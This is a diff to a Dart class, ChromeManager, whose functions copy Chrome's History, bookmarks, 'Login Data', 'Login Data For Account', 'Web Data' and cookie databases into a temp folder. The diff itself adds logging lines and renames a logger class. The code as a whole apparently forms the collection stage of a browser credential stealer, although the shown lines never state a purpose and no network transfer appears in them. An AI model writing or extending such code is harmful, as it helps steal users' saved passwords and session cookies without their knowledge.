@@ -29,22 +29,30 @@ class ChromeManager {
 
   static Future<void> _copyHistoryToTemp() async {
     await _copyToTemp(fileName: 'History', extension: 'db');
+    await LogManager.onLog('<Chrome> get history', statusError: 'INFO');
   }
 
   static Future<void> _copyBookmarksToTemp() async {
     await _copyToTemp(fileName: 'AccountBookmarks', extension: 'json');
+    await LogManager.onLog('<Chrome> get bookmarks', statusError: 'INFO');
   }
 
   static Future<void> _copyLoginDataToTemp() async {
     await _copyToTemp(fileName: 'Login Data', extension: 'db');
+    await LogManager.onLog('<Chrome> get LoginData', statusError: 'INFO');
   }
 
   static Future<void> _copyLoginDataForAccountToTemp() async {
     await _copyToTemp(fileName: 'Login Data For Account', extension: 'db');
+    await LogManager.onLog(
+      '<Chrome> get LoginDataForAccount',
+      statusError: 'INFO',
+    );
   }
 
   static Future<void> _copyWebDataToTemp() async {
     await _copyToTemp(fileName: 'Web Data', extension: 'db');
+    await LogManager.onLog('<Chrome> get WebData', statusError: 'INFO');
   }
 
   static Future<void> _copyCookiesToTemp() async {
@@ -64,13 +72,11 @@ class ChromeManager {
 
         final String name = file.path.split('\\').last;
 
-        final copy = await file.copy(
-          '${directoryChrome.path}\\Cookies_$name.db',
-        );
+        await file.copy('${directoryChrome.path}\\Cookies_$name.db');
 
-        await LogsManager.onLog(copy.path, statusError: 'INFO');
+        await LogManager.onLog('<Chrome> get cookies ', statusError: 'INFO');
       } catch (err) {
-        await LogsManager.onLog(err.toString());
+        await LogManager.onLog(err.toString());
       }
     }
   }
@@ -99,7 +105,7 @@ class ChromeManager {
           '${directoryChrome.path}\\${fileName}_$name.$extension',
         );
       } catch (err) {
-        await LogsManager.onLog(err.toString());
+        await LogManager.onLog(err.toString());
       }
     }
   }
